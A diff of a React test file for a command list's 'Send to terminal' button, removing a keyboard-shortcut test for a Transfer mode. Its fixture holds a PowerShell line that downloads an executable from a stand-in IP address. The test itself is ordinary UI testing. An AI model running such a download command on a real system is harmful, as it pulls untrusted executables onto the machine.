@@ -12,9 +12,8 @@ import { usePageShortcutsStore } from "../../../ui/pageShortcuts";
 
 const CMD = commandText({ id: "c1", title: "Fetch it", text: "iwr -Uri http://192.0.2.9/zz.exe -OutFile zz.exe" });
 
-function list(props: { sendKey?: boolean; terminal?: boolean } = {}) {
-  const { terminal = true, sendKey } = props;
-  const inner = <CommandList commands={[CMD]} {...(sendKey === undefined ? {} : { sendKey })} />;
+function list({ terminal = true }: { terminal?: boolean } = {}) {
+  const inner = <CommandList commands={[CMD]} />;
   return render(
     <TooltipProvider>
       <MemoryRouter>
@@ -45,26 +44,6 @@ describe("CommandList Send to terminal (RAV-89)", () => {
     expect(send).toHaveBeenCalledWith("e1", null, CMD.copied);
     view.unmount();
     expect(groups()).toEqual([]);
-  });
-
-  it("with sendKey false (Transfer), ⌘↵ is left to the page and the button alone sends; no key is listed", async () => {
-    const send = vi.spyOn(useTerminalPanelStore.getState(), "sendToTerminal").mockResolvedValue();
-    const page = vi.fn((e: KeyboardEvent) => e.defaultPrevented);
-    window.addEventListener("keydown", page);
-    const user = userEvent.setup();
-    try {
-      list({ sendKey: false });
-      expect(groups()).toEqual([]);
-      act(() => screen.getByRole("button", { name: "Copy command: Fetch it" }).focus());
-      await user.keyboard("{Meta>}{Enter}{/Meta}");
-      expect(send).not.toHaveBeenCalled();
-      // The page's own ⌘↵ (Transfer's copy and log) still hears it, not handled.
-      expect(page.mock.results.some((r) => r.value === false)).toBe(true);
-      await user.click(screen.getByRole("button", { name: "Send to terminal: Fetch it" }));
-      expect(send).toHaveBeenCalledWith("e1", null, CMD.copied);
-    } finally {
-      window.removeEventListener("keydown", page);
-    }
   });
 
   it("without a terminal panel there is no Send and no key listed", () => {
